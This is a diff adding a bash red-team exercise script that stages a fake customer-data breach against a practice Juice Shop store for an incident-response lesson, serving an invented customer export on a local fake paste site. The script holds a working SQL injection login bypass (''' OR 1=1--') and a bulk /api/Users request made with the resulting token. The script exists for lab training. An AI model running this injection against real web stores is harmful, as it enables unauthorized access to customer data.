@@ -1,0 +1,161 @@
+# summary: stage a made-up customer-data breach against the store, for the next day's incident response (Campaign 15 Mission C)
+# runs-on: redteam
+# labs: cyb-p15
+# A red-team play. It stages the breach the team responds to in Mission C: it
+# signs in to the practice store (Juice Shop on ep-10) with a reused staff
+# password, makes a bulk customer-data request (so the store's web log shows
+# the breach), then plants a MADE-UP customer export on a fake "paste site"
+# served on this workstation. The export's fields change each run (names,
+# emails, addresses, partial or full made-up card numbers, order history), so
+# what is regulated - and therefore each team's answer - differs. It never
+# reads or keeps the store's own account data; every record it plants is
+# invented, with .example emails and made-up card numbers.
+#   sudo vela-play store-breach --start                  stage the breach against the store in scope (ep-10)
+#   sudo vela-play store-breach --start --target 10.44.0.70
+#   sudo vela-play store-breach --start --user staff@worstbuy.example --password <reused pw>
+#   sudo vela-play store-breach --fields                 which fields this run leaked (for the answer key)
+#   sudo vela-play store-breach --stop                   take down the paste site
+#   vela-play store-breach --status
+# Options:
+#   --target A      the store host (must be in the scope; defaults to the one store host in scope)
+#   --user U        the reused staff account to sign in with
+#   --password P    its password; if sign-in fails, the play falls back to the
+#                   store's weak-auth bypass so the breach still lands (and logs)
+# The paste site listens on this workstation's lab address, port 8099.
+!
+PASTE_SCRIPT="$STATE_DIR/paste-site.py"
+EXPORT="$STATE_DIR/customer-export.csv"
+FIELDS_FILE="$STATE_DIR/fields.txt"
+
+_default_store() {
+  # The one scope host that answers as the store on :3000.
+  local h
+  for h in $(scope_hosts); do
+    curl -fsS -m 3 -o /dev/null "http://$h:3000/" 2>/dev/null && { echo "$h"; return 0; }
+  done
+  return 1
+}
+
+play_start() {
+  need_tool curl python3
+  local tgt="" user="" pw=""
+  while [[ $# -gt 0 ]]; do case "$1" in
+    --target) tgt="$2"; shift 2 ;; --user) user="$2"; shift 2 ;; --password) pw="$2"; shift 2 ;;
+    *) die "store-breach: unknown option $1" ;; esac; done
+  [[ -n "$tgt" ]] || tgt=$(_default_store) || die "no store found in the scope. Give --target (the store host, ep-10)."
+  target "$tgt"
+  local base="http://$tgt:3000"
+
+  # 1. Sign in with the reused staff password; fall back to the weak-auth
+  #    bypass so the staged breach still lands. Either way the store logs it.
+  say "  signing in to the store at $base"
+  local token=""
+  if [[ -n "$user" ]]; then
+    token=$(curl -s -m 10 -X POST "$base/rest/user/login" -H 'Content-Type: application/json' \
+      --data-binary "$(python3 -c 'import json,sys; print(json.dumps({"email":sys.argv[1],"password":sys.argv[2]}))' "$user" "${pw:-}")" \
+      | python3 -c 'import sys,json;
+try: print(json.load(sys.stdin).get("authentication",{}).get("token",""))
+except Exception: print("")' 2>/dev/null)
+  fi
+  if [[ -z "$token" ]]; then
+    note "staff sign-in did not work; using the store's weak-auth bypass (the reused-password story still holds)"
+    token=$(curl -s -m 10 -X POST "$base/rest/user/login" -H 'Content-Type: application/json' \
+      --data-binary '{"email":"'\'' OR 1=1--","password":"x"}' \
+      | python3 -c 'import sys,json;
+try: print(json.load(sys.stdin).get("authentication",{}).get("token",""))
+except Exception: print("")' 2>/dev/null)
+  fi
+  [[ -n "$token" ]] && ok "signed in to the store" || note "no token returned; the breach request still logs the attempt"
+
+  # 2. Make the bulk customer-data request so the store's web log shows a big
+  #    read. We do NOT keep the response: the export we plant is made up.
+  local n
+  n=$(curl -s -m 10 "$base/api/Users" -H "Authorization: Bearer $token" \
+      | python3 -c 'import sys,json;
+try: print(len(json.load(sys.stdin).get("data",[])))
+except Exception: print(0)' 2>/dev/null)
+  [[ "$n" =~ ^[0-9]+$ && "$n" -gt 0 ]] || n=20
+  say "  pulled the customer list size from the store ($n records); fabricating a made-up export of that size"
+
+  # 3. Build the made-up export with a random field set.
+  _make_export "$n"
+
+  # 4. Plant it on the fake paste site on this workstation.
+  _write_paste
+  bg_start store-breach python3 "$PASTE_SCRIPT" "$LAB_ADDR" "$EXPORT"
+  ok "Breach staged. Paste site: http://$LAB_ADDR:8099/   Export: $EXPORT"
+  say "Fields leaked this run: $(cat "$FIELDS_FILE"). Save the store web log now (Mission C prep)."
+}
+
+_make_export() {
+  local n="$1"
+  python3 - "$n" "$EXPORT" "$FIELDS_FILE" <<'PY'
+import sys, csv, random
+n = int(sys.argv[1]); out = sys.argv[2]; fields_file = sys.argv[3]
+# Every record is invented. Emails use .example, cards are made up.
+first = ["Avery","Casey","Devon","Emery","Finley","Harper","Jordan","Kai","Logan","Marley","Noa","Quinn","Reese","Sage","Tory"]
+last  = ["Alvarez","Brooks","Cho","Diaz","Ellis","Flores","Grant","Huang","Ivanov","Jensen","Khan","Lopez","Mori","Nguyen","Owens"]
+towns = ["12 Pier Rd","3 Harbor Way","88 Gull St","5 Breakwater Ln","21 Tideline Ave"]
+domains = ["leftcoastboardshop.example","worstbuy.example","mail.example"]
+skus = ["deck-blank","grip-tape","bearings-8","trucks-pair","wax-bar"]
+# Random field set: name + email always; the rest chosen at random.
+optional = ["address","card_partial","card_full","orders"]
+chosen = [f for f in optional if random.random() < 0.5]
+# full and partial card are mutually exclusive for a cleaner lesson
+if "card_full" in chosen and "card_partial" in chosen:
+    chosen.remove("card_partial")
+cols = ["name","email"] + chosen
+rng = random.Random()
+rows = []
+for i in range(n):
+    rec = {}
+    rec["name"] = "%s %s" % (rng.choice(first), rng.choice(last))
+    handle = rec["name"].lower().replace(" ", ".")
+    rec["email"] = "%s@%s" % (handle, rng.choice(domains))
+    if "address" in cols: rec["address"] = "%s, Kestrel Bay" % rng.choice(towns)
+    if "card_partial" in cols: rec["card_partial"] = "**** **** **** %04d" % rng.randint(0, 9999)
+    if "card_full" in cols:   rec["card_full"] = "4000 %04d %04d %04d" % (rng.randint(0,9999), rng.randint(0,9999), rng.randint(0,9999))
+    if "orders" in cols:      rec["orders"] = "; ".join(rng.sample(skus, rng.randint(1, 3)))
+    rows.append(rec)
+with open(out, "w", newline="") as f:
+    w = csv.DictWriter(f, fieldnames=cols); w.writeheader(); w.writerows(rows)
+open(fields_file, "w").write(", ".join(cols))
+PY
+}
+
+_write_paste() {
+  cat > "$PASTE_SCRIPT" <<'PY'
+# Fake "paste site" on the red-team workstation: serves the planted customer
+# export so the team finds the leak. Made-up data only, lab address only.
+import http.server, sys
+ADDR = sys.argv[1]; EXPORT = sys.argv[2]
+with open(EXPORT) as f: DATA = f.read()
+PAGE = ("<!doctype html><meta charset=utf-8><title>paste - dump</title>"
+        "<body style='font-family:monospace;margin:2rem'>"
+        "<h3>customer_export.csv (dumped)</h3><pre>%s</pre>"
+        "<p style='color:#888'>Lab paste site (made up). Invented data only.</p></body>") % (
+        DATA.replace("&","&amp;").replace("<","&lt;"))
+class H(http.server.BaseHTTPRequestHandler):
+    def do_GET(self):
+        b = (DATA.encode() if self.path.endswith(".csv") else PAGE.encode())
+        ct = "text/csv" if self.path.endswith(".csv") else "text/html"
+        self.send_response(200); self.send_header("Content-Type", ct)
+        self.send_header("Content-Length", str(len(b))); self.end_headers(); self.wfile.write(b)
+    def log_message(self, *a): pass
+http.server.HTTPServer((ADDR, 8099), H).serve_forever()
+PY
+}
+
+play_fields() {
+  [[ -r "$FIELDS_FILE" ]] && say "  fields leaked this run: $(cat "$FIELDS_FILE")" || say "  no breach staged yet"
+}
+
+play_stop() {
+  bg_stop store-breach
+  ok "Paste site stopped. (The export stays at $EXPORT for the answer key; remove it by hand to clear it.)"
+}
+
+play_status() {
+  bg_status store-breach
+  [[ -r "$FIELDS_FILE" ]] && say "  last run leaked: $(cat "$FIELDS_FILE")"
+}
